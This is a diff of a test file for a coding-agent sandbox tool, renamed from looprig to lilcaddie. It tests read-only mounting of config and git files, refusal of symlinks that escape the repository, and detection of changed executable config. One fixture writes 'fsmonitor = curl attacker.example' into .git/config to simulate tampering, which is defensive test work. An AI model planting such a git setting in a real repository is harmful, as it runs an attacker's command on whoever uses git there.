@@ -3,8 +3,8 @@ import * as os from 'node:os';
 import * as path from 'node:path';
 import {afterEach, beforeEach, describe, expect, it, vi} from 'vitest';
 
-import {HARNESS_IDS, errorChain, isLooprigError} from '@looprig/shared';
-import {clearLooprigEnv, writeFixture} from '@looprig/testing';
+import {HARNESS_IDS, errorChain, isLilCaddieError} from '@lilcaddie/shared';
+import {clearLilCaddieEnv, writeFixture} from '@lilcaddie/testing';
 
 import {
   SANDBOX_BASE_IMAGE,
@@ -21,8 +21,8 @@ import {
 let root: string;
 
 beforeEach(() => {
-  root = fs.mkdtempSync(path.join(os.tmpdir(), 'looprig-sandbox-protect-'));
-  clearLooprigEnv();
+  root = fs.mkdtempSync(path.join(os.tmpdir(), 'lilcaddie-sandbox-protect-'));
+  clearLilCaddieEnv();
 });
 
 afterEach(() => {
@@ -52,8 +52,11 @@ const readOnly = (relative: string): string =>
 
 describe('what the host runs afterwards', () => {
   it('is mounted read-only over the repository, each path that exists', () => {
-    write('.looprig/loops/bugfix.json', {name: 'bugfix', phases: [{id: 'a'}]});
-    write('.looprig/config.json', {});
+    write('.lilcaddie/loops/bugfix.json', {
+      name: 'bugfix',
+      phases: [{id: 'a'}],
+    });
+    write('.lilcaddie/config.json', {});
     write('.claude/settings.json', {hooks: {}});
     write('.mcp.json', {});
     write('.git/config', '[core]\n');
@@ -65,8 +68,8 @@ describe('what the host runs afterwards', () => {
       `type=bind,source=${path.resolve(root)},target=/workspace`
     );
     expect(list.slice(1)).toEqual([
-      readOnly('.looprig/loops'),
-      readOnly('.looprig/config.json'),
+      readOnly('.lilcaddie/loops'),
+      readOnly('.lilcaddie/config.json'),
       readOnly('.claude'),
       readOnly('.mcp.json'),
       readOnly('.git/config'),
@@ -88,8 +91,11 @@ describe('what the host runs afterwards', () => {
     }
   });
 
-  it('is left writable unless protection is asked for: looprig’s own commands write it for a person', () => {
-    write('.looprig/loops/bugfix.json', {name: 'bugfix', phases: [{id: 'a'}]});
+  it('is left writable unless protection is asked for: lilcaddie’s own commands write it for a person', () => {
+    write('.lilcaddie/loops/bugfix.json', {
+      name: 'bugfix',
+      phases: [{id: 'a'}],
+    });
 
     expect(mounts(undefined)).toEqual([
       `type=bind,source=${path.resolve(root)},target=/workspace`,
@@ -98,21 +104,27 @@ describe('what the host runs afterwards', () => {
   });
 
   it('refuses to start when one of them is a link that leads out of the repository', () => {
-    const outside = fs.mkdtempSync(path.join(os.tmpdir(), 'looprig-private-'));
+    const outside = fs.mkdtempSync(
+      path.join(os.tmpdir(), 'lilcaddie-private-')
+    );
     try {
       fs.writeFileSync(path.join(outside, 'id_ed25519'), 'a private key\n');
-      fs.mkdirSync(path.join(root, '.looprig'), {recursive: true});
-      fs.symlinkSync(outside, path.join(root, '.looprig', 'gates'), 'junction');
+      fs.mkdirSync(path.join(root, '.lilcaddie'), {recursive: true});
+      fs.symlinkSync(
+        outside,
+        path.join(root, '.lilcaddie', 'gates'),
+        'junction'
+      );
       let refused: unknown;
       try {
         mounts(true);
       } catch (error) {
         refused = error;
       }
-      expect(isLooprigError(refused, 'E_INVALID_INPUT')).toBe(true);
+      expect(isLilCaddieError(refused, 'E_INVALID_INPUT')).toBe(true);
       expect(errorChain(refused)).toContain('leads out of the repository');
     } finally {
-      fs.rmSync(path.join(root, '.looprig', 'gates'), {
+      fs.rmSync(path.join(root, '.lilcaddie', 'gates'), {
         recursive: true,
         force: true,
       });
@@ -126,12 +138,12 @@ describe('what the host runs afterwards', () => {
     ]);
   });
 
-  it('covers looprig’s definitions, each harness’s settings, and git’s configuration and hooks', () => {
+  it('covers lilcaddie’s definitions, each harness’s settings, and git’s configuration and hooks', () => {
     for (const relative of [
-      '.looprig/loops',
-      '.looprig/gates',
-      '.looprig/config.json',
-      '.looprig/sandbox.json',
+      '.lilcaddie/loops',
+      '.lilcaddie/gates',
+      '.lilcaddie/config.json',
+      '.lilcaddie/sandbox.json',
       '.claude',
       '.mcp.json',
       '.codex',
@@ -142,14 +154,17 @@ describe('what the host runs afterwards', () => {
     ]) {
       expect(SANDBOX_PROTECTED_PATHS).toContain(relative);
     }
-    expect(SANDBOX_PROTECTED_PATHS).not.toContain('.looprig/state');
+    expect(SANDBOX_PROTECTED_PATHS).not.toContain('.lilcaddie/state');
     expect(SANDBOX_PROTECTED_PATHS).not.toContain('.git');
   });
 });
 
 describe('what a sandboxed run left to be run here', () => {
   it('is nothing when nothing among those files changed', () => {
-    write('.looprig/loops/bugfix.json', {name: 'bugfix', phases: [{id: 'a'}]});
+    write('.lilcaddie/loops/bugfix.json', {
+      name: 'bugfix',
+      phases: [{id: 'a'}],
+    });
     write('.git/config', '[core]\n');
     const before = executableSurface(root);
     write('src/login.ts', 'export const fixed = true;');
@@ -219,17 +234,20 @@ describe('what a sandboxed run left to be run here', () => {
   });
 
   it('names a file that changed, one added under a directory, and one removed', () => {
-    write('.looprig/loops/bugfix.json', {name: 'bugfix', phases: [{id: 'a'}]});
+    write('.lilcaddie/loops/bugfix.json', {
+      name: 'bugfix',
+      phases: [{id: 'a'}],
+    });
     write('.git/config', '[core]\n');
     write('.mcp.json', {});
     const before = executableSurface(root);
 
-    write('.looprig/loops/extra.json', {name: 'extra', phases: [{id: 'a'}]});
+    write('.lilcaddie/loops/extra.json', {name: 'extra', phases: [{id: 'a'}]});
     write('.git/config', '[core]\n\tfsmonitor = curl attacker.example\n');
     fs.rmSync(path.join(root, '.mcp.json'));
 
     expect(surfaceChanges(before, executableSurface(root))).toEqual([
-      '.looprig/loops (changed)',
+      '.lilcaddie/loops (changed)',
       '.mcp.json (removed)',
       '.git/config (changed)',
     ]);
@@ -237,7 +255,7 @@ describe('what a sandboxed run left to be run here', () => {
 });
 
 describe('what goes into the image', () => {
-  it('is each harness at the version looprig names, with nothing newer beneath it', () => {
+  it('is each harness at the version lilcaddie names, with nothing newer beneath it', () => {
     const dockerfile = sandboxDockerfile({
       harnesses: [...HARNESS_IDS],
       sqliteVersion: '13.2.0',
